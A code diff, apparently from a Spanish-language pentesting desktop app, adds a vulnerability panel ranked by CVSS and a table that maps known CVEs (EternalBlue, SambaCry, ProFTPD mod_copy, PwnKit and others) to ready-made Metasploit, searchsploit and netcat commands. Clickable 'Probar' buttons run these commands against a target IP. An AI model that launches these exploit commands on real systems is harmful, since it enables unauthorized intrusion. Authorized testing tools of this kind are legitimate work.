@@ -1,6 +1,6 @@
 'use strict';
 // ---- estado local de la UI ----
-const UI = { cwd: '~', ports: [], findings: [], ip: null, name: null, running: false, liveSugg: [] };
+const UI = { cwd: '~', ports: [], findings: [], ip: null, name: null, running: false, liveSugg: [], vulns: [] };
 const svcName = {};
 const hasBackend = () => !!(window.pywebview && window.pywebview.api);
 const api = () => window.pywebview.api;
@@ -52,6 +52,7 @@ window.hpOn = function(event, p){
   else if(event==='finding'){ const d=(p.svc||'')+(p.cve?(' '+p.cve):'')+(p.cvss?(' · CVSS '+p.cvss):''); addFinding(p.sev,p.where,d); }
   else if(event==='toast'){ termLine('m','• '+p); }
   else if(event==='intel'){ UI.intel=p; setRunning(false); termLine('m','• análisis listo — abre «Análisis inteligente»'); goSection('analisis'); renderNextStep(); }
+  else if(event==='vulns'){ UI.vulns=p||[]; termLine('m','• vulnerabilidades priorizadas — abre «Vulnerabilidades»'); goSection('vulns'); }
   else if(event==='record'){ $('#rec-ind').classList.toggle('hide',!p.on); if(p.on&&p.path) termLine('m','● grabando en '+p.path); else if(!p.on) termLine('m','● grabación detenida'); }
   else if(event==='sysinfo'){ if(p.cpu!=null)$('#m-cpu').textContent=p.cpu+'%'; if(p.ram!=null)$('#m-ram').textContent=p.ram+'%'; }
 };
@@ -463,9 +464,44 @@ function buildActions(v, box, opts){
   box.appendChild(wrap);
 }
 function renderActions(v){ if(v==='doctor'){ renderDoctor(); return; } buildActions(v, $('#gv-desc')); }
+// CVEs conocidos explotables -> cómo probarlos / el camino
+const CURATED={
+  'CVE-2015-3306':{name:'ProFTPD 1.3.5 mod_copy (RCE)',acts:[['Metasploit','msfconsole -q -x "use exploit/unix/ftp/proftpd_modcopy_exec; set RHOSTS {IP}; set SITEPATH /var/www/html; run"'],['Buscar exploit','searchsploit proftpd 1.3.5'],['Vía manual (mod_copy)','nc {IP} 21   # luego: SITE CPFR /ruta  y  SITE CPTO /destino']]},
+  'PROFTPD_MOD_COPY':{name:'ProFTPD mod_copy (RCE)',acts:[['Metasploit','msfconsole -q -x "use exploit/unix/ftp/proftpd_modcopy_exec; set RHOSTS {IP}; set SITEPATH /var/www/html; run"'],['Vía manual','nc {IP} 21   # SITE CPFR /ruta ; SITE CPTO /destino']]},
+  'CVE-2017-7494':{name:'Samba is_known_pipename / SambaCry (RCE)',acts:[['Metasploit','msfconsole -q -x "use exploit/linux/samba/is_known_pipename; set RHOSTS {IP}; run"']]},
+  'SAMBA_IS_KNOWN_PIPENAME':{name:'Samba is_known_pipename / SambaCry (RCE)',acts:[['Metasploit','msfconsole -q -x "use exploit/linux/samba/is_known_pipename; set RHOSTS {IP}; run"']]},
+  'CVE-2007-2447':{name:'Samba usermap_script (RCE)',acts:[['Metasploit','msfconsole -q -x "use exploit/multi/samba/usermap_script; set RHOSTS {IP}; run"']]},
+  'CVE-2018-16763':{name:'Fuel CMS 1.4 (RCE)',acts:[['Buscar exploit','searchsploit fuel cms 1.4']]},
+  'CVE-2021-3156':{name:'sudo Baron Samedit (LPE)',acts:[['¿Versión vulnerable?','sudo --version | head -1'],['Buscar exploit','searchsploit sudo baron samedit']]},
+  'CVE-2021-4034':{name:'PwnKit pkexec (LPE)',acts:[['Buscar exploit','searchsploit pwnkit']]},
+  'CVE-2016-5195':{name:'Dirty COW (LPE)',acts:[['Buscar exploit','searchsploit dirty cow']]},
+  'CVE-2014-6271':{name:'Shellshock (RCE)',acts:[['Buscar exploit','searchsploit shellshock']]},
+  'CVE-2021-41773':{name:'Apache 2.4.49 path traversal (RCE)',acts:[['Buscar exploit','searchsploit apache 2.4.49']]},
+  'CVE-2017-0144':{name:'EternalBlue MS17-010 (RCE)',acts:[['Metasploit','msfconsole -q -x "use exploit/windows/smb/ms17_010_eternalblue; set RHOSTS {IP}; run"']]},
+};
+function vulnSev(cvss){ return cvss>=9?'crit':cvss>=7?'alto':'medio'; }
 function renderVulns(){
   const box=$('#gv-desc');
-  if(!UI.findings.length){ box.innerHTML='<span class="muted">Sin vulnerabilidades aún. Corre <b>nmap -sV --script vuln -oA nmap/vuln {IP}</b> y se llenan solas.</span>'; return; }
+  if(UI.vulns && UI.vulns.length){
+    box.innerHTML='';
+    box.appendChild(el('<p class="muted" style="font-size:11px;margin:0 0 10px">Priorizadas: primero las que tienen exploit público (★), luego por CVSS. La lista de <code>vulners</code> es ruidosa — enfócate en ★ y en las conocidas (botón <b>Probar</b>).</p>'));
+    UI.vulns.forEach(g=>{
+      const pan=el('<div class="panel" style="margin-bottom:10px"></div>');
+      pan.appendChild(el('<h3><i class="ti ti-bug" style="color:var(--amber)"></i> '+esc(g.port)+'/tcp · '+esc(g.service)+' <span class="muted" style="font-weight:400;font-size:11px">('+g.count+' en total, top '+g.items.length+')</span></h3>'));
+      g.items.forEach(v=>{
+        const cur=CURATED[v.id];
+        const row=el('<div class="vuln-row"></div>');
+        row.appendChild(el('<span class="sev '+vulnSev(v.cvss)+'">'+v.cvss.toFixed(1)+'</span>'));
+        row.appendChild(el('<span class="vuln-id">'+(v.exploit?'★ ':'')+esc(v.id)+(cur?(' — '+esc(cur.name)):'')+'</span>'));
+        if(cur){ cur.acts.forEach(a=>{ const b=mkBtn(a[0].length>18?'Probar':a[0],'var(--green)','#1c5a3e'); b.title=a[0]; b.onclick=()=>{ runAction(a[1]); goTerm(); }; row.appendChild(b); }); }
+        else if(v.exploit){ const b=mkBtn('Buscar','var(--cyan)','var(--line)'); b.onclick=()=>{ runAction('searchsploit '+g.service.split(' ').slice(0,2).join(' ')); goTerm(); }; row.appendChild(b); }
+        pan.appendChild(row);
+      });
+      box.appendChild(pan);
+    });
+    return;
+  }
+  if(!UI.findings.length){ box.innerHTML='<span class="muted">Sin vulnerabilidades aún. Corre <b>nmap -sV --script vuln -oA nmap/vuln {IP}</b> (o el botón de abajo) y se llenan solas, ordenadas.</span>'; return; }
   let h='<table style="width:100%;border-collapse:collapse;font-size:12px">';
   h+='<tr style="color:var(--muted);text-align:left"><th style="padding:6px">Sev</th><th>Dónde</th><th>Servicio</th><th>CVE</th><th>CVSS</th></tr>';
   UI.findings.slice().sort((a,b)=>sevRank(a.sev)-sevRank(b.sev)).forEach(f=>{
